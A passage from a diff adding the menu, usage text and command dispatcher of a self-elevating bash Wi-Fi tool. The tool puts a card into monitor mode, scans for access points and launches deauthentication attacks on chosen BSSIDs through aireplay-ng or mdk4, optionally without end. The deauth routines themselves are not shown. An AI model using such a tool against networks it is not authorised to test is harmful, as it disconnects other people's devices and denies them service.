+  printf '  rfkill  soft=%s\n' "${rk:-n/a}"
+  printf '  mon-vif %s\n' "$([[ -d /sys/class/net/${IFACE%mon}mon ]] && echo "${IFACE%mon}mon present" || echo "creates ${IFACE%mon}mon (working path)")"
+  printf '  tools   %s\n' "$(have aireplay-ng && echo aireplay-ng; have mdk4 && echo mdk4)"
+}
+
+menu() {
+  [[ -n $IFACE ]] || IFACE=$(detect_iface 2>/dev/null || true)
+  if [[ $(cur_type) == monitor ]]; then
+    warn "$IFACE is already in monitor mode (an earlier run left it there?) — '6' resets it"
+  fi
+  while :; do
+    printf '\n%s=== wifi-mode ===%s\n' "$c_b" "$c_0"
+    printf '  1) scan for APs\n  2) monitor mode\n  3) back to managed/connect\n  4) deauth\n  5) status\n  6) reset (stuck card)\n  7) watch deauths\n  8) diag (RX+inject check)\n  9) clean temp files\n  q) quit\n'
+    read -r -p "> " ch || exit 0
+    ch=${ch#sudo }; ch=${ch#sudo}   # tolerate muscle memory
+    [[ -n $ch ]] || continue
+    case $ch in
+      1) scan;;
+      2) do_monitor;;
+      3) do_managed;;
+      4) do_deauth;;
+      5) do_status;;
+      6) do_reset;;
+      7) do_watch;;
+      8) do_diag;;
+      9) do_clean;;
+      q|Q) exit 0;;
+      *) warn "1-9 or q";;
+    esac
+    printf '\n%s-- enter to continue --%s' "$c_d" "$c_0"; read -r _ || true
+  done
+}
+
+usage() {
+  cat <<EOF
+wifi-mode — adapter mode, AP scan, deauth (single card, self-elevating)
+
+  wifi-mode                 interactive menu
+  wifi-mode status          show adapter/mode/channel/driver
+  wifi-mode mon [iface]     switch to monitor mode
+  wifi-mode managed [iface] back to managed + NetworkManager
+  wifi-mode scan [pat]      list nearby APs (optional name filter)
+  wifi-mode deauth          scan, pick targets, fire
+  wifi-mode deauth -a BSSID -c CH [-n ROUNDS] [-m]
+                            default engine: aireplay-ng directed+broadcast + client discovery
+                            -m: force mdk4 (traffic-based; sends nothing to an idle AP)
+                            -n: rounds (0 = endless)
+  wifi-mode watch [pcap]    capture deauth/auth frames to prove they leave
+  wifi-mode diag            RX + injection self-test
+  wifi-mode reset [iface]   force a clean managed state on a stuck card
+  wifi-mode clean           delete runtime temp files + stray monitor vifs
+  wifi-mode --dry-run <sub> print the commands, touch nothing
+
+Single card = one role at a time: to deauth a target AP you must be in monitor
+on that AP's channel, so the card can't also be serving it.
+EOF
+}
+
+main() {
+  while (( $# )); do
+    case $1 in
+      --dry-run) DRY=1; shift ;;
+      -h|--help) usage; exit 0 ;;
+      *) break ;;
+    esac
+  done
+  maybe_elevate_st=1
+  case ${1:-} in status|st) maybe_elevate_st=0 ;; esac
+  (( maybe_elevate_st )) && maybe_elevate "$@"
+  case ${1:-menu} in
+    mon|monitor)   shift; do_monitor "${1:-}" ;;
+    managed|up)    shift; do_managed "${1:-}" ;;
+    scan|ls)       shift; scan "${1:-}" ;;
+    deauth|d)      shift; do_deauth "$@" ;;
+    reset|fix)     shift; do_reset "${1:-}" ;;
+    clean|purge)   shift; do_clean ;;
+    watch|sniff)   shift; do_watch "${1:-}" ;;
+    diag|doctor)   shift; do_diag "${1:-}" ;;
+    status|st)     shift; do_status "${1:-}" ;;
+    menu)          menu ;;
+    *)             usage; exit 1 ;;
+  esac
+}
+
+main "$@"
